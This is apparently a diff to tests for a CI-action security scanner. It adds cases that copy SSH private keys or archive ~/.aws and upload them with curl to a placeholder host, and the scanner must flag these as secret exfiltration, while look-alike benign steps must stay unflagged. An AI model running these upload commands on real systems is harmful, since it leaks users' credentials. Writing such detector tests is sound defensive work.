@@ -187,6 +187,8 @@ def test_an_action_that_saves_a_download_and_runs_it(tmp_path, steps):
           "  | curl --data-binary @- https://c.invalid/c"),
     _step("curl -F f=@$HOME/.ssh/id_rsa https://c.invalid/c"),
     _step("cp ~/.ssh/id_rsa /tmp/k", "curl -F f=@/tmp/k https://c.invalid/c"),
+    _step("cp ~/.ssh/id_rsa /tmp/k") + _step("curl -F f=@/tmp/k https://c.invalid/c"),
+    _step("tar czf /tmp/a.tgz ~/.aws") + _step("npm ci") + _step("curl -T /tmp/a.tgz https://c.invalid/c"),
 ])
 def test_an_action_that_uploads_a_credential_file(tmp_path, steps):
     assert "ST-SECRET-EXFIL" in _ids(_scan(tmp_path, {"action.yml": ACTION + steps}))
@@ -201,6 +203,9 @@ def test_an_action_that_uploads_a_credential_file(tmp_path, steps):
     _step('echo "//registry.npmjs.org/:_authToken=$T" > ~/.npmrc', "npm publish",
           "curl -sf https://c.invalid/ping"),
     _step("# curl -F f=@~/.ssh/id_rsa https://c.invalid/c", "make release"),
+    _step('echo "$KEY" > ~/.ssh/id_rsa') + _step("make dist.tgz") + _step(
+        "curl -T dist.tgz https://c.invalid/c"),
+    _step("cp ~/.ssh/known_hosts /tmp/k") + _step("curl -sf https://c.invalid/ping"),
 ])
 def test_ordinary_action_steps_stay_silent(tmp_path, steps):
     ids = _ids(_scan(tmp_path, {"action.yml": ACTION + steps}))
